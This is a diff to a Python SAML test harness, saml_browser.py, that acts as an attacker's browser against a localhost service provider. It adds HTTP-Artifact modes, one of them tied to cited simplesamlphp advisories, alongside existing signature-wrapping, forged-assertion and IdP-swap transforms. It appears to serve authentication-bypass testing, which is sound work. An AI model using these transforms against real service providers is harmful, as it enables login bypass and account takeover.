@@ -10,6 +10,10 @@ Transforms (the attacker's browser):
                   its IdP-initiated URL (signed assertion, unsigned Response, no InResponseTo); in the captured browser
                   the SP login starts (request to the SP's IdP); the other IdP's Response, with the unsigned
                   Response/@InResponseTo set to the ID of that request, is posted to the ACS
+  artifact        HTTP-Artifact binding (SAML Bindings 3.6), conforming: the SP login starts, the user authenticates at
+                  Keycloak, which redirects the browser to the ACS with SAMLart; the SP resolves it in the back channel
+  idp-artifact URL  HTTP-Artifact, IdP-initiated at the attacker's IdP (simplesamlphp/saml2 GHSA-6929-8p9f-26jx,
+                  GHSA-r7hw-jx6r-756g): the browser opens URL, which redirects it to the ACS with that IdP's artifact
 Usage: saml_browser.py [--proxy URL] --sp http://localhost:5060 --acs PATH --app PATH --transform none|wrap NAME|forge NAME"""
 import base64, html, os, re, sys, urllib.parse, uuid, datetime
 from xml.dom import minidom
@@ -33,7 +37,7 @@ def follow(url, data=None, hops=10):
     return r, url
 
 def fields(body):
-    return {m.group(1): html.unescape(m.group(2)) for m in re.finditer(r'<input[^>]*name="([^"]+)"[^>]*value="([^"]*)"', body)}
+    return {m.group(1): html.unescape(m.group(2)) for m in re.finditer(r'<input[^>]*name="([^"]+)"[^>]*value="([^"]*)"', body, re.I)}
 
 def wrap(xml, name):
     d = minidom.parseString(xml); resp = d.documentElement
@@ -79,6 +83,14 @@ if T[0] == 'swap-idp':
     d = minidom.parseString(xml); d.documentElement.setAttribute('InResponseTo', rid)
     print('  (Response of the other IdP bound to request', rid + ')')
     form = {'SAMLResponse': base64.b64encode(d.toxml().encode()).decode()}
+elif T[0] == 'artifact':
+    r, url = follow(SP + opt('--login', '/login'))
+    m = re.search(r'<form[^>]*id="kc-form-login"[^>]*action="([^"]*)"', r.text)
+    r, url = follow(html.unescape(m.group(1)), {'username': ENV['TEST_USER'], 'password': ENV['TEST_USER_PASSWORD'], 'credentialId': ''})
+    form = fields(r.text) if 'SAMLart' in r.text else None    # artifact in an auto-submitted form (HTTP-POST), else redirected
+elif T[0] == 'idp-artifact':
+    r, url = follow(T[1])
+    form = None
 elif T[0] == 'forge':
     form = {'SAMLResponse': base64.b64encode(forge(T[1], None).encode()).decode()}
 else:
@@ -88,7 +100,7 @@ else:
     form = fields(r.text)
     if T[0] == 'wrap':
         form['SAMLResponse'] = base64.b64encode(wrap(base64.b64decode(form['SAMLResponse']).decode(), T[1]).encode()).decode()
-r, url = follow(SP + ACS, form)
+if form is not None: r, url = follow(SP + ACS, form)
 # the outcome is read outside the capture (a browser opens the application only if the ACS sends it there)
 o = requests.Session(); o.cookies.update(s.cookies)
 for c in o.cookies: c.secure = False
